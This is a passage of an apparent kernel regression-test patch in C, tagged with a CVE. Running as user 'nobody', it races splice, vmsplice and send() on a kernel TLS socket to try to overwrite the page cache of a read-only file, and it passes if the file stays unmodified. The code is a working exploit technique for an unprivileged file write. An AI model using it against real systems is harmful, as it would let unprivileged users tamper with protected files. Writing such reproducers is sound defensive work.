++static void do_attack(size_t len)
++{
++	unsigned char payload[FILE_SIZE];
++	char filler[FILLER_LEN];
++	loff_t off = 0;
++
++	tls_fd = create_tls_socket();
++	SAFE_PIPE(pipe_fd);
++	SAFE_SOCKETPAIR(AF_UNIX, SOCK_STREAM, 0, pair_fd);
++
++	SAFE_SPLICE(file_fd, &off, pipe_fd[1], NULL, len, 0);
++	SAFE_SPLICE(pipe_fd[0], NULL, tls_fd, NULL, len, SPLICE_F_MORE);
++
++	/*
++	 * The 16 bytes are allocated right after the record's encryption
++	 * buffer, so the buffer cloned by send() starts right after them.
++	 * The length must be the AEAD tag size for the copy cursor to skip
++	 * exactly to the cloned buffer.
++	 */
++	memset(filler, 'C', sizeof(filler));
++	SAFE_SEND(1, pair_fd[0], filler, sizeof(filler), 0);
++	SAFE_SPLICE(pair_fd[1], NULL, pipe_fd[1], NULL, sizeof(filler), 0);
++	SAFE_SPLICE(pipe_fd[0], NULL, tls_fd, NULL, sizeof(filler),
++		    SPLICE_F_MORE);
++
++	memset(payload, PAYLOAD, sizeof(payload));
++	SAFE_SEND(1, tls_fd, payload, len, MSG_MORE);
++	SAFE_SEND(1, tls_fd, "Z", 1, 0);
++
++	close_fds();
++}
++
++static void pin_to_cpu(int cpu)
++{
++	cpu_set_t set;
++
++	if (cpu < 0)
++		return;
++
++	CPU_ZERO(&set);
++	CPU_SET(cpu, &set);
++
++	/* Failure only means a worse chance of winning the race. */
++	sched_setaffinity(0, sizeof(set), &set);
++}
++
++/*
++ * The send() of the helper must run at the same time as the page feeds of
++ * the main thread, so give the two threads a CPU each when possible.
++ */
++static int pick_cpus(void)
++{
++	cpu_set_t set;
++	int cpu;
++	int found = 0;
++
++	CPU_ZERO(&set);
++
++	if (sched_getaffinity(0, sizeof(set), &set) < 0)
++		return -1;
++
++	for (cpu = 0; cpu < CPU_SETSIZE && found < 2; cpu++) {
++		if (!CPU_ISSET(cpu, &set))
++			continue;
++
++		if (!found)
++			main_cpu = cpu;
++		else
++			helper_cpu = cpu;
++
++		found++;
++	}
++
++	return found == 2 ? 0 : -1;
++}
++
++/*
++ * Runs in the helper thread, where tst_brk() must not be used. Record the
++ * error and let the main thread report it or treat the attempt as lost.
++ */
++static void helper_send(const void *buf, size_t len)
++{
++	ssize_t ret;
++
++	do {
++		ret = send(tls_fd, buf, len, MSG_MORE);
++	} while (ret == -1 && errno == EINTR);
++
++	if (ret == -1)
++		helper_send_error = errno;
++	else if ((size_t)ret != len)
++		helper_send_error = -1;
++}
++
++static void *race_sender(void *arg)
++{
++	(void)arg;
++
++	pin_to_cpu(helper_cpu);
++	tst_atomic_store(1, &helper_ready);
++
++	for (;;) {
++		/*
++		 * A flag separate from the step, so that a STEP_SENT or
++		 * STEP_OPENED store can never overwrite the stop request
++		 * published by cleanup().
++		 */
++		if (tst_atomic_load(&helper_stop))
++			return NULL;
++
++		switch (tst_atomic_load(&helper_step)) {
++		case STEP_OPEN:
++			helper_send(helper_payload, 1);
++			tst_atomic_store(STEP_OPENED, &helper_step);
++			break;
++		case STEP_SEND:
++			helper_send(helper_payload, helper_payload_len);
++			tst_atomic_store(STEP_SENT, &helper_step);
++			break;
++		default:
++			sched_yield();
++			break;
++		}
++	}
++}
++
++/*
++ * ENOSPC and short sends mean that the helper's message did not fit in the
++ * record ring because the race was lost, not that the test is broken.
++ */
++static void check_helper_send(void)
++{
++	if (!helper_send_error)
++		return;
++
++	if (helper_send_error == ENOSPC || helper_send_error < 0) {
++		helper_send_error = 0;
++		return;
++	}
++
++	tst_brk(TBROK, "helper thread send() failed: %s",
++		strerror(helper_send_error));
++}
++
++static void wait_helper(int step)
++{
++	while (tst_atomic_load(&helper_step) != step)
++		sched_yield();
++
++	check_helper_send();
++}
++
++static void drain_tls_socket(void)
++{
++	unsigned char buf[4096];
++	ssize_t ret;
++
++	for (;;) {
++		ret = recv(tls_fd, buf, sizeof(buf), MSG_DONTWAIT);
++
++		if (ret > 0)
++			continue;
++
++		if (ret == -1 && errno == EINTR)
++			continue;
++
++		break;
++	}
++
++	if (ret == -1 && errno != EAGAIN && errno != EWOULDBLOCK)
++		tst_brk(TBROK | TERRNO, "recv() failed");
++}
++
++/*
++ * One race attempt. The file page, the filler page and the user page are fed
++ * to the record from a single splice, while the helper sends into the same
++ * record. len + 1 payload bytes are sent so that the wrap consumes the first
++ * one-byte slot before reaching the file page.
++ */
++static void race_attempt(size_t len)
++{
++	unsigned char filler[FILLER_LEN];
++	unsigned char gadget = 0;
++	struct iovec iov;
++	size_t filler_len = FILLER_LEN - len;
++	loff_t off = 0;
++
++	memset(filler, 'C', sizeof(filler));
++	helper_payload_len = len + 1;
++
++	/* The helper opens the record with a single plaintext byte. */
++	tst_atomic_store(STEP_OPEN, &helper_step);
++	wait_helper(STEP_OPENED);
++
++	/*
++	 * Splicing the filler into the pipe copies it into a page fragment of
++	 * this thread. The file feed of the splice below then allocates the
++	 * record's next encryption buffer right after that data, which is what
++	 * lets the helper's clone coalesce with the filler entry.
++	 */
++	SAFE_SEND(1, pair_fd[0], filler, filler_len, 0);
++	SAFE_SPLICE(file_fd, &off, pipe_fd[1], NULL, len, 0);
++	SAFE_SPLICE(pair_fd[1], NULL, pipe_fd[1], NULL, filler_len, 0);
++
++	iov.iov_base = &gadget;
++	iov.iov_len = 1;
++
++	if (vmsplice(pipe_fd[1], &iov, 1, 0) != 1)
++		tst_brk(TBROK | TERRNO, "vmsplice() failed");
++
++	/*
++	 * The helper's send must win the record lock between the feed of the
++	 * filler page and the feed of the user page.
++	 */
++	tst_atomic_store(STEP_SEND, &helper_step);
++	SAFE_SPLICE(pipe_fd[0], NULL, tls_fd, NULL,
++		    len + filler_len + 1, 0);
++	wait_helper(STEP_SENT);
++	tst_atomic_store(STEP_IDLE, &helper_step);
++
++	SAFE_SEND(1, tls_fd, "Z", 1, 0);
++	drain_tls_socket();
++}
++
++static void run_race(void)
++{
++	unsigned int attempts = 0;
++
++	while (tst_remaining_runtime()) {
++		race_attempt(1 + attempts % RACE_MAX_LEN);
++
++		if (check_file())
++			return;
++
++		attempts++;
++	}
++
++	tst_res(TPASS, "page cache was not modified");
++	tst_res(TDEBUG, "raced %u attempts, the race may have been lost",
++		attempts);
++}
++
++static void run(void)
++{
++	size_t i;
++
++	if (race_mode) {
++		run_race();
++		return;
++	}
++
++	for (i = 0; i < MAX_ATTEMPTS; i++) {
++		do_attack(FIRST_LEN + 32 * i);
++
++		if (check_file())
++			return;
++	}
++
++	tst_res(TPASS, "page cache was not modified");
++}
++
++static void setup_race(void)
++{
++	size_t i;
++
++	tls_fd = create_tls_socket();
++	SAFE_PIPE(pipe_fd);
++	SAFE_SOCKETPAIR(AF_UNIX, SOCK_STREAM, 0, pair_fd);
++
++	/*
++	 * The first byte is a dummy, the rest is the payload that lands in
++	 * the file page.
++	 */
++	helper_payload[0] = RACE_DUMMY;
++	for (i = 1; i < sizeof(helper_payload); i++)
++		helper_payload[i] = PAYLOAD;
++
++	helper_send_error = 0;
++	tst_atomic_store(STEP_IDLE, &helper_step);
++	tst_atomic_store(0, &helper_ready);
++	tst_atomic_store(0, &helper_stop);
++
++	if (!pick_cpus()) {
++		tst_bind_to_cpu(main_cpu);
++		tst_res(TINFO, "racing the helper thread on CPU %d",
++			helper_cpu);
++	}
++
++	SAFE_PTHREAD_CREATE(&helper_thread, NULL, race_sender, NULL);
++	helper_started = 1;
++
++	while (!tst_atomic_load(&helper_ready))
++		sched_yield();
++}
++
++static void setup(void)
++{
++	struct passwd *pw;
++	unsigned char buf[FILE_SIZE];
++	int fd;
++
++	pw = SAFE_GETPWNAM("nobody");
++
++	fd = SAFE_OPEN(TEST_FILE, O_RDWR | O_CREAT | O_TRUNC, 0444);
++	memset(buf, PATTERN, sizeof(buf));
++	SAFE_WRITE(SAFE_WRITE_ALL, fd, buf, sizeof(buf));
++	SAFE_FSYNC(fd);
++	SAFE_CLOSE(fd);
++	SAFE_CHMOD(TEST_FILE, 0444);
++
++	select_trigger();
++
++	SAFE_SETGID(pw->pw_gid);
++	SAFE_SETUID(pw->pw_uid);
++
++	file_fd = SAFE_OPEN(TEST_FILE, O_RDONLY);
++
++	if (race_mode)
++		setup_race();
++}
++
++static void cleanup(void)
++{
++	if (helper_started) {
++		tst_atomic_store(1, &helper_stop);
++		SAFE_PTHREAD_JOIN(helper_thread, NULL);
++		helper_started = 0;
++	}
++
++	close_fds();
++
++	if (file_fd != -1)
++		SAFE_CLOSE(file_fd);
++}
++
++static struct tst_test test = {
++	.setup = setup,
++	.cleanup = cleanup,
++	.test_all = run,
++	.needs_root = 1,
++	.needs_tmpdir = 1,
++	.needs_kconfigs = (const char *[]) {
++		"CONFIG_TLS",
++		NULL
++	},
++	.runtime = RACE_RUNTIME,
++	.tags = (const struct tst_tag[]) {
++		{"linux-git", "80a141905909ae1f46938180e7fb8c7291363c9a"},
++		{"CVE", "2026-145930"},
++		{}
++	},
++};
++
++#else
++
++TST_TEST_TCONF("linux/tls.h is missing");
++
++#endif
 -- 
-2.98.0.rc1.299.g237ac43ce3-goog
+2.56.1
 
 
 -- 
